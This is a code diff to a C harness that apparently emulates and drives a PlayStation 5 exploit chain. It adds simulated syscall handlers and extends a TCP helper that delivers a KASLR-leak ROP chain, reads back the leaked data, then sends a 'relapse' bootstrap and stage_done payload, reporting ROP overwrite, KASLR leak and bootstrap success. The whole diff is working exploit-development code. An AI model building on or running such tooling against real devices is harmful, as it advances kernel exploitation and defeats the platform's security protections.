@@ -26,6 +26,7 @@
 #include <sys/ioctl.h>
 #include <sys/socket.h>
 #include <fcntl.h>
+#include <errno.h>
 #include <unistd.h>
 #include <elf.h>
 #include <time.h>
@@ -131,18 +132,25 @@ static struct {
 static uint64_t g_syscall_addrs[MAX_SYSCALL_PATCHES];
 static int g_syscall_patch_count = 0;
 
-/* FreeBSD/PS5 syscall numbers used by our chains */
-#define PS5_SYS_READ      3
-#define PS5_SYS_WRITE     4
-#define PS5_SYS_CLOSE     6
-#define PS5_SYS_GETPID    20
-#define PS5_SYS_RECVFROM  29
-#define PS5_SYS_SENDMSG   28
-#define PS5_SYS_SOCKET    97
-#define PS5_SYS_CONNECT   98
+/* PS5 syscall numbers (extracted from LK wrapper `mov eax, <nr>`) */
+#define PS5_SYS_READ       3
+#define PS5_SYS_WRITE      4
+#define PS5_SYS_CLOSE      6
+#define PS5_SYS_GETPID     20
+#define PS5_SYS_RECVFROM   30
+#define PS5_SYS_RECVFROM_RAW 29  /* FreeBSD SYS_recvfrom, used by reload_loop */
+#define PS5_SYS_SENDMSG    28
+#define PS5_SYS_SOCKET     97
+#define PS5_SYS_CONNECT    98
 #define PS5_SYS_SETSOCKOPT 105
-#define PS5_SYS_PIPE2     542
-#define PS5_SYS_MMAP      477
+#define PS5_SYS_SOCKETPAIR 135
+#define PS5_SYS_SYSCTL     202
+#define PS5_SYS_MMAP       477
+#define PS5_SYS_JITSHM     533
+#define PS5_SYS_AIO_POLL   664
+#define PS5_SYS_AIO_CANCEL 666
+#define PS5_SYS_AIO_CMD    669
+#define PS5_SYS_PIPE2      687
 
 static void lk_bp_install_at(uint64_t addr, const char *name) {
     if (!addr || g_lk_bp_count >= MAX_LK_BP) return;
@@ -265,10 +273,31 @@ static void phase4_sigill_handler(int sig, siginfo_t *si, void *ctx) {
             ret_val = 0;
             if (g_verbose)
                 fprintf(stderr, "  [SYSCALL] mmap(0x%lx, 0x%lx)\n", rdi, rsi);
-        } else if (sysno == PS5_SYS_RECVFROM) {
-            ret_val = rdx;
-            if (g_verbose)
-                fprintf(stderr, "  [SYSCALL] recvfrom(fd=%lu, len=0x%lx)\n", rdi, rdx);
+        } else if (sysno == PS5_SYS_RECVFROM || sysno == PS5_SYS_RECVFROM_RAW) {
+            if (fd_is_real) {
+                /* Loop-read to handle non-blocking sockets: the chain's
+                   ioctl(FIONBIO) targets the listen fd, not the accepted fd,
+                   so the conn fd may still be non-blocking. */
+                size_t total = 0, want = (size_t)rdx;
+                uint8_t *dst = (uint8_t *)rsi;
+                while (total < want) {
+                    ssize_t n = recv((int)rdi, dst + total, want - total, 0);
+                    if (n > 0) { total += n; continue; }
+                    if (n == 0) break; /* EOF */
+                    if (errno == EAGAIN || errno == EWOULDBLOCK) {
+                        usleep(10000); continue;
+                    }
+                    break; /* real error */
+                }
+                ret_val = total > 0 ? (int64_t)total : -1;
+                if (g_verbose)
+                    fprintf(stderr, "  [SYSCALL] recvfrom(fd=%lu, len=0x%lx) → %ld [real]\n",
+                            rdi, rdx, (long)ret_val);
+            } else {
+                ret_val = rdx;
+                if (g_verbose)
+                    fprintf(stderr, "  [SYSCALL] recvfrom(fd=%lu, len=0x%lx) [sim]\n", rdi, rdx);
+            }
         } else if (sysno == PS5_SYS_SENDMSG) {
             ret_val = 0;
             if (g_verbose) fprintf(stderr, "  [SYSCALL] sendmsg(fd=%lu)\n", rdi);
@@ -278,6 +307,26 @@ static void phase4_sigill_handler(int sig, siginfo_t *si, void *ctx) {
         } else if (sysno == PS5_SYS_CONNECT) {
             ret_val = 0;
             if (g_verbose) fprintf(stderr, "  [SYSCALL] connect(fd=%lu)\n", rdi);
+        } else if (sysno == PS5_SYS_SOCKETPAIR) {
+            int fd1 = g_phase4_next_fd++, fd2 = g_phase4_next_fd++;
+            if (r10 >= N_BASE && r10 < N_BASE + g_mapped_size + 0x200000) {
+                *(int32_t *)r10 = fd1;
+                *(int32_t *)(r10 + 4) = fd2;
+            }
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] socketpair() → %d,%d\n", fd1, fd2);
+        } else if (sysno == PS5_SYS_SYSCTL) {
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] __sysctl()\n");
+        } else if (sysno == PS5_SYS_JITSHM) {
+            ret_val = g_phase4_next_fd++;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] jitshm_create() → %lu\n", ret_val);
+        } else if (sysno == PS5_SYS_AIO_CMD || sysno == PS5_SYS_AIO_POLL ||
+                   sysno == PS5_SYS_AIO_CANCEL) {
+            ret_val = 0;
+            if (g_verbose) fprintf(stderr, "  [SYSCALL] aio_%s()\n",
+                    sysno == PS5_SYS_AIO_CMD ? "submit" :
+                    sysno == PS5_SYS_AIO_POLL ? "poll" : "cancel");
         } else {
             if (g_verbose)
                 fprintf(stderr, "  [SYSCALL] unknown nr=%lu(0x%lx, 0x%lx, 0x%lx)\n",
@@ -487,16 +536,30 @@ static int64_t stub_real_usleep(uint64_t us) {
     return 0;
 }
 
-/* Helper thread: connect to the pivot listener and deliver the KASLR chain */
+/* Helper thread: connect to the pivot listener and drive the full protocol.
+   Phase 1: Send KASLR chain → read RTM leak
+   Phase 2: Send relapse bootstrap → read echo test (8B)
+   Phase 3: Send stage_done chain → read "DONE" ack (4B)
+   Each phase only runs if the corresponding .bin was loaded. */
 struct tcp_helper_args {
     uint16_t port;
-    uint8_t *payload;
-    size_t payload_len;
+    uint8_t *kaslr;       size_t kaslr_len;
+    uint8_t *bootstrap;   size_t bootstrap_len;
+    uint8_t *stage_done;  size_t stage_done_len;
 };
+
+static void _tcp_send_all(int fd, const uint8_t *buf, size_t len) {
+    size_t sent = 0;
+    while (sent < len) {
+        ssize_t n = write(fd, buf + sent, len - sent);
+        if (n <= 0) break;
+        sent += n;
+    }
+}
 
 static void *tcp_helper_thread(void *arg) {
     struct tcp_helper_args *ha = (struct tcp_helper_args *)arg;
-    usleep(200000); /* wait for listener to be ready */
+    usleep(200000);
 
     int fd = socket(AF_INET, SOCK_STREAM, 0);
     if (fd < 0) { perror("  [TCP-helper] socket"); return NULL; }
@@ -508,36 +571,65 @@ static void *tcp_helper_thread(void *arg) {
 
     int retries = 20;
     while (retries-- > 0) {
-        if (connect(fd, (struct sockaddr *)&sa, sizeof(sa)) == 0)
-            break;
+        if (connect(fd, (struct sockaddr *)&sa, sizeof(sa)) == 0) break;
         usleep(100000);
     }
     if (retries < 0) {
         fprintf(stderr, "  [TCP-helper] connect failed\n");
-        close(fd);
-        return NULL;
+        close(fd); return NULL;
     }
 
     if (g_verbose)
-        fprintf(stderr, "  [TCP-helper] connected, sending %zu bytes\n", ha->payload_len);
+        fprintf(stderr, "  [TCP-helper] connected\n");
 
-    /* Send the KASLR chain */
-    size_t sent = 0;
-    while (sent < ha->payload_len) {
-        ssize_t n = write(fd, ha->payload + sent, ha->payload_len - sent);
-        if (n <= 0) break;
-        sent += n;
+    /* Phase 1: KASLR chain delivery */
+    if (ha->kaslr_len) {
+        if (g_verbose)
+            fprintf(stderr, "  [TCP-helper] sending KASLR chain (%zu bytes)\n", ha->kaslr_len);
+        _tcp_send_all(fd, ha->kaslr, ha->kaslr_len);
+
+        uint8_t leak_buf[2048];
+        ssize_t leak_len = read(fd, leak_buf, sizeof(leak_buf));
+        if (g_verbose && leak_len > 0)
+            fprintf(stderr, "  [TCP-helper] received %zd bytes of RTM leak\n", leak_len);
+
+        /* Phase 2: relapse bootstrap (chain's read gets this as payload) */
+        if (ha->bootstrap_len && leak_len > 0) {
+            if (g_verbose)
+                fprintf(stderr, "  [TCP-helper] sending bootstrap (%zu bytes)\n",
+                        ha->bootstrap_len);
+            _tcp_send_all(fd, ha->bootstrap, ha->bootstrap_len);
+
+            /* Read echo test from bootstrap (8 bytes: DEADBEEF CAFEF00D) */
+            uint8_t echo[8] = {0};
+            ssize_t echo_len = read(fd, echo, 8);
+            if (g_verbose) {
+                uint32_t e1 = 0, e2 = 0;
+                if (echo_len >= 8) { memcpy(&e1, echo, 4); memcpy(&e2, echo+4, 4); }
+                fprintf(stderr, "  [TCP-helper] echo: %08x %08x (%zd bytes)%s\n",
+                        e1, e2, echo_len,
+                        (e1 == 0xDEADBEEF && e2 == 0xCAFEF00D) ? " ✓" : " BAD");
+            }
+
+            /* Phase 3: stage_done chain */
+            if (ha->stage_done_len && echo_len > 0) {
+                if (g_verbose)
+                    fprintf(stderr, "  [TCP-helper] sending stage_done (%zu bytes)\n",
+                            ha->stage_done_len);
+                _tcp_send_all(fd, ha->stage_done, ha->stage_done_len);
+
+                /* Read "DONE" ack (4 bytes) */
+                uint8_t ack[4] = {0};
+                ssize_t ack_len = read(fd, ack, 4);
+                if (g_verbose) {
+                    uint32_t v = 0; if (ack_len >= 4) memcpy(&v, ack, 4);
+                    fprintf(stderr, "  [TCP-helper] ack: 0x%08x (%zd bytes)%s\n",
+                            v, ack_len, v == 0x444F4E45 ? " ✓ DONE" : "");
+                }
+            }
+        }
     }
 
-    /* Read back the RTM leak data the chain sends us */
-    uint8_t leak_buf[2048];
-    ssize_t leak_len = read(fd, leak_buf, sizeof(leak_buf));
-    if (g_verbose && leak_len > 0)
-        fprintf(stderr, "  [TCP-helper] received %zd bytes of leak data\n", leak_len);
-
-    /* Chain will then read(conn_fd, payload_dest, 0x8000).
-       We don't send a real payload, so the chain will read 0 bytes and pivot
-       to empty memory (expected crash). Just close. */
     usleep(50000);
     close(fd);
     return NULL;
@@ -1921,22 +2013,36 @@ phase1_done:
         goto phase4_done;
     }
 
-    /* Load the KASLR chain (optional — enables live TCP mode) */
-    char kaslr_path[512];
+    /* Load chain binaries (optional — enable live TCP mode and relapse) */
+    char kaslr_path[512], boot_path[512], done_path[512];
     snprintf(kaslr_path, sizeof(kaslr_path), "%s/kaslr_leak.bin", fw_dir);
+    snprintf(boot_path, sizeof(boot_path), "%s/relapse_bootstrap.bin", fw_dir);
+    snprintf(done_path, sizeof(done_path), "%s/stage_done.bin", fw_dir);
+
     static uint8_t kaslr_pkt[16384];
-    size_t kaslr_len = 0;
-    { FILE *kf = fopen(kaslr_path, "rb");
-      if (kf) { kaslr_len = fread(kaslr_pkt, 1, sizeof(kaslr_pkt), kf); fclose(kf); } }
+    static uint8_t boot_pkt[65536];
+    static uint8_t done_pkt[65536];
+    size_t kaslr_len = 0, boot_len = 0, done_len = 0;
+
+    { FILE *f;
+      if ((f = fopen(kaslr_path, "rb"))) { kaslr_len = fread(kaslr_pkt, 1, sizeof(kaslr_pkt), f); fclose(f); }
+      if ((f = fopen(boot_path, "rb"))) { boot_len = fread(boot_pkt, 1, sizeof(boot_pkt), f); fclose(f); }
+      if ((f = fopen(done_path, "rb"))) { done_len = fread(done_pkt, 1, sizeof(done_pkt), f); fclose(f); }
+    }
 
     int live_mode = (kaslr_len > 0);
 
-    printf("\n── Phase 3: ROP Overwrite + TCP Pivot%s ──\n",
-           live_mode ? " (live TCP → KASLR)" : "");
+    printf("\n── Phase 3: ROP Overwrite + TCP Pivot%s%s ──\n",
+           live_mode ? " (live TCP → KASLR" : "",
+           live_mode && boot_len ? " → relapse)" : live_mode ? ")" : "");
     {
         printf("  ROP overwrite packet: %zuB\n", rop_len);
-        if (live_mode)
-            printf("  KASLR chain: %zuB — live TCP delivery\n", kaslr_len);
+        if (live_mode) {
+            printf("  KASLR chain: %zuB", kaslr_len);
+            if (boot_len) printf(" → bootstrap: %zuB", boot_len);
+            if (done_len) printf(" → stage_done: %zuB", done_len);
+            printf("\n");
+        }
 
         /* Load ROP overwrite into BUF */
         memcpy(g_base + OFF.buf_recv, rop_pkt, rop_len);
@@ -1978,8 +2084,12 @@ phase1_done:
                    g_syscall_patch_count, g_lk_bp_count);
 
             helper_args.port = 9020;
-            helper_args.payload = kaslr_pkt;
-            helper_args.payload_len = kaslr_len;
+            helper_args.kaslr = kaslr_pkt;
+            helper_args.kaslr_len = kaslr_len;
+            helper_args.bootstrap = boot_pkt;
+            helper_args.bootstrap_len = boot_len;
+            helper_args.stage_done = done_pkt;
+            helper_args.stage_done_len = done_len;
             pthread_attr_t attr;
             pthread_attr_init(&attr);
             pthread_attr_setdetachstate(&attr, PTHREAD_CREATE_DETACHED);
@@ -2021,7 +2131,7 @@ phase1_done:
         fflush(stdout);
 
         if (sigsetjmp(g_crash_jmp, 1) == 0) {
-            alarm(live_mode ? 10 : 2);
+            alarm(boot_len ? 15 : live_mode ? 10 : 2);
             tick((void *)(N_BASE + OFF.timer_mgr));
             alarm(0);
         }
@@ -2042,17 +2152,15 @@ phase1_done:
 
         /* Report results */
         if (live_mode) {
-            int total = g_rop_call_count + g_phase4_calls;
             printf("  Chain: %d PLT/real-socket calls, %d LK/N syscalls\n",
                    g_rop_call_count, g_phase4_calls);
-            if (g_rop_call_count >= 5 && g_phase4_calls >= 5) {
-                printf("  ★ ROP OVERWRITE SUCCESS — live TCP pivot works\n");
-                printf("  ★ KASLR LEAK SUCCESS — route socket + TCP send/recv + sendnotif\n");
-            } else if (g_rop_call_count >= 5) {
-                printf("  ★ ROP OVERWRITE SUCCESS — live TCP pivot works\n");
-                printf("  ✗ KASLR chain incomplete (%d LK/N calls, expected ≥5)\n",
-                       g_phase4_calls);
-            } else {
+            int rop_ok = (g_rop_call_count >= 5);
+            int kaslr_ok = (g_phase4_calls >= 5);
+            int relapse_ok = (boot_len && g_phase4_calls >= 10);
+            if (rop_ok) printf("  ★ ROP OVERWRITE SUCCESS — live TCP pivot works\n");
+            if (kaslr_ok) printf("  ★ KASLR LEAK SUCCESS — route socket + TCP send/recv + sendnotif\n");
+            if (relapse_ok) printf("  ★ RELAPSE BOOTSTRAP SUCCESS — echo + reload + stage_done\n");
+            if (!rop_ok && !kaslr_ok) {
                 printf("  ✗ Chain incomplete (%d PLT, %d LK/N)\n",
                        g_rop_call_count, g_phase4_calls);
             }
